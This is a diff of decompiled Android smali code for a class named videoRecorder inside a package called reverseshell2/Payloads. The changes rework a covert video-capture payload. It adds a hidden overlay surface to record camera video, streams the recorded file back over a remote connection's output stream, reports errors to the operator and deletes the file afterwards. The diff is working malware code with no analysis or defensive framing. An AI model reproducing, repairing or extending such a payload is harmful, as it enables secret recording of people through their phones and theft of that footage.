+    .line 97
+    :try_start_1
+    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->windowManager:Landroid/view/WindowManager;
 
-    iput v2, v1, Landroid/view/WindowManager$LayoutParams;->gravity:I
-
-    .line 92
-    iget-object v2, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->windowManager:Landroid/view/WindowManager;
-
-    iget-object v3, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->surfaceView:Landroid/view/SurfaceView;
-
-    invoke-interface {v2, v3, v1}, Landroid/view/WindowManager;->addView(Landroid/view/View;Landroid/view/ViewGroup$LayoutParams;)V
-
-    .line 93
     iget-object v2, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->surfaceView:Landroid/view/SurfaceView;
 
-    invoke-virtual {v2}, Landroid/view/SurfaceView;->getHolder()Landroid/view/SurfaceHolder;
+    invoke-interface {v0, v2, v1}, Landroid/view/WindowManager;->addView(Landroid/view/View;Landroid/view/ViewGroup$LayoutParams;)V
 
-    move-result-object v2
+    const/4 v0, 0x1
 
-    new-instance v3, Lcom/example/reverseshell2/Payloads/videoRecorder$1;
+    .line 98
+    iput-boolean v0, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->viewAdded:Z
+    :try_end_1
+    .catch Ljava/lang/Exception; {:try_start_1 .. :try_end_1} :catch_0
 
-    invoke-direct {v3, p0, p1, p2}, Lcom/example/reverseshell2/Payloads/videoRecorder$1;-><init>(Lcom/example/reverseshell2/Payloads/videoRecorder;ILjava/io/OutputStream;)V
+    .line 106
+    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->surfaceView:Landroid/view/SurfaceView;
 
-    invoke-interface {v2, v3}, Landroid/view/SurfaceHolder;->addCallback(Landroid/view/SurfaceHolder$Callback;)V
+    invoke-virtual {v0}, Landroid/view/SurfaceView;->getHolder()Landroid/view/SurfaceHolder;
 
-    .line 177
+    move-result-object v0
+
+    new-instance v1, Lcom/example/reverseshell2/Payloads/videoRecorder$1;
+
+    invoke-direct {v1, p0, p1, p2}, Lcom/example/reverseshell2/Payloads/videoRecorder$1;-><init>(Lcom/example/reverseshell2/Payloads/videoRecorder;ILjava/io/OutputStream;)V
+
+    invoke-interface {v0, v1}, Landroid/view/SurfaceHolder;->addCallback(Landroid/view/SurfaceHolder$Callback;)V
+
+    return-void
+
+    :catch_0
+    move-exception v0
+
+    move-object p1, v0
+
+    .line 100
+    invoke-virtual {p1}, Ljava/lang/Exception;->printStackTrace()V
+
+    .line 101
+    const-string p1, "Overlay permission not granted\n"
+
+    invoke-direct {p0, p2, p1}, Lcom/example/reverseshell2/Payloads/videoRecorder;->writeAsync(Ljava/io/OutputStream;Ljava/lang/String;)V
+
+    .line 102
+    invoke-virtual {p0}, Lcom/example/reverseshell2/Payloads/videoRecorder;->stopSelf()V
+
+    return-void
+
+    :catch_1
+    move-exception v0
+
+    move-object p1, v0
+
+    .line 78
+    invoke-virtual {p1}, Ljava/io/IOException;->printStackTrace()V
+
+    .line 79
+    invoke-virtual {p0}, Lcom/example/reverseshell2/Payloads/videoRecorder;->stopSelf()V
+
     return-void
 .end method
 
 .method public videoStop(Ljava/io/OutputStream;)V
-    .locals 5
-    .param p1, "outputStream"    # Ljava/io/OutputStream;
+    .locals 4
 
-    .line 180
+    if-nez p1, :cond_0
+
+    .line 172
+    invoke-direct {p0}, Lcom/example/reverseshell2/Payloads/videoRecorder;->cleanup()V
+
+    .line 173
+    invoke-virtual {p0}, Lcom/example/reverseshell2/Payloads/videoRecorder;->stopSelf()V
+
+    return-void
+
+    .line 176
+    :cond_0
     iget-object v0, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->mediaRecorder:Landroid/media/MediaRecorder;
 
-    if-eqz v0, :cond_1
+    const-string v1, "Video Service Not Started\n"
 
-    .line 182
+    if-nez v0, :cond_1
+
+    .line 177
+    invoke-direct {p0, p1, v1}, Lcom/example/reverseshell2/Payloads/videoRecorder;->writeAsync(Ljava/io/OutputStream;Ljava/lang/String;)V
+
+    .line 178
+    invoke-direct {p0}, Lcom/example/reverseshell2/Payloads/videoRecorder;->cleanup()V
+
+    .line 179
+    invoke-virtual {p0}, Lcom/example/reverseshell2/Payloads/videoRecorder;->stopSelf()V
+
+    return-void
+
+    .line 183
+    :cond_1
     :try_start_0
     invoke-virtual {v0}, Landroid/media/MediaRecorder;->stop()V
     :try_end_0
-    .catch Ljava/lang/IllegalStateException; {:try_start_0 .. :try_end_0} :catch_0
-
-    .line 195
-    goto :goto_0
-
-    .line 183
-    :catch_0
-    move-exception v0
-
-    .line 184
-    .local v0, "e":Ljava/lang/IllegalStateException;
-    new-instance v1, Ljava/lang/Thread;
-
-    new-instance v2, Lcom/example/reverseshell2/Payloads/videoRecorder$2;
-
-    invoke-direct {v2, p0, p1}, Lcom/example/reverseshell2/Payloads/videoRecorder$2;-><init>(Lcom/example/reverseshell2/Payloads/videoRecorder;Ljava/io/OutputStream;)V
-
-    invoke-direct {v1, v2}, Ljava/lang/Thread;-><init>(Ljava/lang/Runnable;)V
+    .catch Ljava/lang/RuntimeException; {:try_start_0 .. :try_end_0} :catch_0
 
     .line 194
-    invoke-virtual {v1}, Ljava/lang/Thread;->start()V
+    invoke-direct {p0}, Lcom/example/reverseshell2/Payloads/videoRecorder;->releaseRecorder()V
 
-    .line 196
-    .end local v0    # "e":Ljava/lang/IllegalStateException;
-    :goto_0
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->mediaRecorder:Landroid/media/MediaRecorder;
-
-    invoke-virtual {v0}, Landroid/media/MediaRecorder;->reset()V
+    .line 195
+    invoke-direct {p0}, Lcom/example/reverseshell2/Payloads/videoRecorder;->cleanup()V
 
     .line 197
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->mediaRecorder:Landroid/media/MediaRecorder;
+    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->videoFile:Ljava/io/File;
 
-    invoke-virtual {v0}, Landroid/media/MediaRecorder;->release()V
+    if-eqz v0, :cond_2
 
-    .line 198
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->camera:Landroid/hardware/Camera;
+    invoke-virtual {v0}, Ljava/io/File;->exists()Z
 
-    invoke-virtual {v0}, Landroid/hardware/Camera;->lock()V
+    move-result v0
 
-    .line 199
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->camera:Landroid/hardware/Camera;
+    if-eqz v0, :cond_2
 
-    invoke-virtual {v0}, Landroid/hardware/Camera;->release()V
-
-    .line 200
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->windowManager:Landroid/view/WindowManager;
-
-    iget-object v1, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->surfaceView:Landroid/view/SurfaceView;
-
-    invoke-interface {v0, v1}, Landroid/view/WindowManager;->removeView(Landroid/view/View;)V
-
-    .line 202
     iget-object v0, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->videoFile:Ljava/io/File;
 
     invoke-virtual {v0}, Ljava/io/File;->length()J
@@ -503,60 +841,59 @@
 
     const-wide/16 v2, 0x0
 
-    cmp-long v4, v0, v2
+    cmp-long v0, v0, v2
 
-    if-eqz v4, :cond_0
+    if-eqz v0, :cond_2
 
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->videoFile:Ljava/io/File;
-
-    invoke-virtual {v0}, Ljava/io/File;->exists()Z
-
-    move-result v0
-
-    if-eqz v0, :cond_0
-
-    .line 203
+    .line 198
     iget-object v0, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->videoFile:Ljava/io/File;
 
     invoke-virtual {p0, v0, p1}, Lcom/example/reverseshell2/Payloads/videoRecorder;->sendData(Ljava/io/File;Ljava/io/OutputStream;)V
 
-    goto :goto_1
+    goto :goto_0
 
-    .line 205
-    :cond_0
-    new-instance v0, Ljava/lang/Thread;
+    .line 200
+    :cond_2
+    const-string v0, "Error in getting Video\n"
 
-    new-instance v1, Lcom/example/reverseshell2/Payloads/videoRecorder$3;
+    invoke-direct {p0, p1, v0}, Lcom/example/reverseshell2/Payloads/videoRecorder;->writeAsync(Ljava/io/OutputStream;Ljava/lang/String;)V
 
-    invoke-direct {v1, p0, p1}, Lcom/example/reverseshell2/Payloads/videoRecorder$3;-><init>(Lcom/example/reverseshell2/Payloads/videoRecorder;Ljava/io/OutputStream;)V
+    .line 201
+    invoke-virtual {p0}, Lcom/example/reverseshell2/Payloads/videoRecorder;->stopSelf()V
 
-    invoke-direct {v0, v1}, Ljava/lang/Thread;-><init>(Ljava/lang/Runnable;)V
+    .line 203
+    :goto_0
+    iget-object p1, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->videoFile:Ljava/io/File;
 
-    .line 220
-    invoke-virtual {v0}, Ljava/lang/Thread;->start()V
+    if-eqz p1, :cond_3
 
-    .line 222
-    :goto_1
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->videoFile:Ljava/io/File;
+    .line 204
+    invoke-virtual {p1}, Ljava/io/File;->delete()Z
 
-    invoke-virtual {v0}, Ljava/io/File;->delete()Z
+    :cond_3
+    return-void
 
-    goto :goto_2
+    .line 185
+    :catch_0
+    invoke-direct {p0, p1, v1}, Lcom/example/reverseshell2/Payloads/videoRecorder;->writeAsync(Ljava/io/OutputStream;Ljava/lang/String;)V
 
-    .line 224
-    :cond_1
-    new-instance v0, Ljava/lang/Thread;
+    .line 186
+    invoke-direct {p0}, Lcom/example/reverseshell2/Payloads/videoRecorder;->releaseRecorder()V
 
-    new-instance v1, Lcom/example/reverseshell2/Payloads/videoRecorder$4;
+    .line 187
+    invoke-direct {p0}, Lcom/example/reverseshell2/Payloads/videoRecorder;->cleanup()V
 
-    invoke-direct {v1, p0, p1}, Lcom/example/reverseshell2/Payloads/videoRecorder$4;-><init>(Lcom/example/reverseshell2/Payloads/videoRecorder;Ljava/io/OutputStream;)V
+    .line 188
+    iget-object p1, p0, Lcom/example/reverseshell2/Payloads/videoRecorder;->videoFile:Ljava/io/File;
 
-    invoke-direct {v0, v1}, Ljava/lang/Thread;-><init>(Ljava/lang/Runnable;)V
+    if-eqz p1, :cond_4
 
-    .line 233
-    invoke-virtual {v0}, Ljava/lang/Thread;->start()V
+    .line 189
+    invoke-virtual {p1}, Ljava/io/File;->delete()Z
 
-    .line 235
-    :goto_2
+    .line 191
+    :cond_4
+    invoke-virtual {p0}, Lcom/example/reverseshell2/Payloads/videoRecorder;->stopSelf()V
+
     return-void
 .end method
